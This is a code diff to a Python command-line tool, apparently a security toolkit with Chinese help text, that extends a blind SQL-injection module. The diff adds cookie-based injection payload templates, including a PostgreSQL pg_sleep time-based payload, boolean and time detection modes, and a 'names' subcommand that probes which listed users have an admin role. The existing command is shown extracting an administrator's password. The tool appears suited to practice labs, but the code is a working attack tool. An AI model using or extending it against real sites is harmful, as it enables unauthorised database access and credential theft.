@@ -16,8 +16,10 @@ def _handle_run(args: argparse.Namespace) -> int:
         table=args.table,
         column=args.column,
         where_clause=args.where,
-        quote=args.quote,
-        comment=args.comment,
+        payload_template=args.payload_template,
+        mode=args.mode,
+        sleep_seconds=args.sleep,
+        time_threshold=args.threshold,
         max_length=args.max_length,
         char_min=args.char_min,
         char_max=args.char_max,
@@ -46,6 +48,56 @@ def _handle_run(args: argparse.Namespace) -> int:
     print()
     print(f"[+] 提取结果：{result['password']}")
     print(f"[+] 共请求 {result['requests']} 次，失败 {result['errors']} 次")
+    return 0
+
+
+def _handle_names(args: argparse.Namespace) -> int:
+    """逐个判定名单里的名字，输出命中的管理员候选。"""
+    from ruasecbox.modules.sqli.names import check_names
+
+    if args.names_file:
+        try:
+            with open(args.names_file, "r", encoding="utf-8-sig") as fh:
+                names_text = fh.read()
+        except OSError as exc:
+            print(f"[x] 读不了名单文件：{exc}", file=sys.stderr)
+            return 1
+    else:
+        names_text = args.names or ""
+
+    if not names_text.strip():
+        print("[x] 名单为空", file=sys.stderr)
+        return 1
+
+    injector = BlindInjector(
+        url=args.url,
+        cookie_template=args.cookie_template,
+        payload_template=args.payload_template,
+        mode=args.mode,
+        success_flag=args.success_flag,
+        sleep_seconds=args.sleep,
+        time_threshold=args.threshold,
+        delay=args.delay,
+        timeout=args.timeout,
+        retries=args.retries,
+        proxy=args.proxy,
+        verbose=False,
+    )
+
+    def on_progress(name: str, hit: bool) -> None:
+        print(f"{'[+] 命中' if hit else '[-]     '} {name}")
+
+    try:
+        hits = check_names(injector, names_text, args.condition, on_progress)
+    except KeyboardInterrupt:
+        print("\n[!] 已中断", file=sys.stderr)
+        return 130
+    except Exception as exc:  # noqa: BLE001
+        print(f"[x] {exc}", file=sys.stderr)
+        return 1
+
+    print()
+    print(f"[+] 命中 {len(hits)} 个：{hits}")
     return 0
 
 
@@ -89,14 +141,31 @@ def register_subparser(subparsers: argparse._SubParsersAction) -> None:
         help="WHERE 条件（默认: username='administrator'）",
     )
     run_parser.add_argument(
-        "--quote",
-        default="'",
-        help="闭合符（默认: 单引号；数字型注入传空字符串；括号包裹可传 \"')\"）",
+        "--payload-template",
+        default="' AND ({condition})--;",
+        help=(
+            "payload 模板：用 {condition} 表示注入条件、{sleep} 表示 sleep 秒数。"
+            "例如 PostgreSQL 时间盲注：\"'||(SELECT CASE WHEN ({condition}) "
+            "THEN pg_sleep({sleep}) ELSE pg_sleep(0) END)--\""
+        ),
     )
     run_parser.add_argument(
-        "--comment",
-        default="--;",
-        help="注释符（默认: --; ；PostgreSQL/Oracle 常用 -- ；MySQL 也可用 #）",
+        "--mode",
+        choices=("boolean", "time"),
+        default="boolean",
+        help="判据类型：boolean=看页面文本，time=看响应耗时（默认: boolean）",
+    )
+    run_parser.add_argument(
+        "--sleep",
+        type=float,
+        default=2.0,
+        help="时间模式的 sleep 秒数（默认: 2.0）",
+    )
+    run_parser.add_argument(
+        "--threshold",
+        type=float,
+        default=0.6,
+        help="时间模式的判定阈值系数（默认: 0.6）",
     )
     run_parser.add_argument(
         "--max-length",
@@ -146,3 +215,40 @@ def register_subparser(subparsers: argparse._SubParsersAction) -> None:
         help="打印每次请求的 payload 与响应",
     )
     run_parser.set_defaults(handler=_handle_run)
+
+    names_parser = sqli_subparsers.add_parser(
+        "names",
+        help="名单判定：逐个问「他是不是管理员」",
+    )
+    names_parser.add_argument("--url", required=True, help="目标 URL")
+    names_parser.add_argument(
+        "--cookie-template",
+        required=True,
+        help="Cookie 模板（含 {payload}）",
+    )
+    names_parser.add_argument(
+        "--payload-template",
+        default="' AND ({condition})--;",
+        help="payload 模板（含 {condition}）",
+    )
+    names_parser.add_argument(
+        "--condition",
+        default="(SELECT COUNT(*) FROM users WHERE username='{name}' AND role='admin')>0",
+        help="管理员判定条件，用 {name} 表示名单里的名字",
+    )
+    names_parser.add_argument("--names", default="", help="名单，一行一个")
+    names_parser.add_argument("--names-file", default="", help="从 UTF-8 文件读名单")
+    names_parser.add_argument(
+        "--mode",
+        choices=("boolean", "time"),
+        default="boolean",
+        help="判据类型",
+    )
+    names_parser.add_argument("--sleep", type=float, default=2.0, help="时间模式的 sleep 秒数")
+    names_parser.add_argument("--threshold", type=float, default=0.6, help="时间模式的阈值系数")
+    names_parser.add_argument("--success-flag", default="Welcome back", help="布尔判据的成功文本")
+    names_parser.add_argument("--delay", type=float, default=0.0, help="请求间隔")
+    names_parser.add_argument("--timeout", type=float, default=10.0, help="请求超时")
+    names_parser.add_argument("--retries", type=int, default=2, help="失败重试次数")
+    names_parser.add_argument("--proxy", default="", help="代理地址")
+    names_parser.set_defaults(handler=_handle_names)
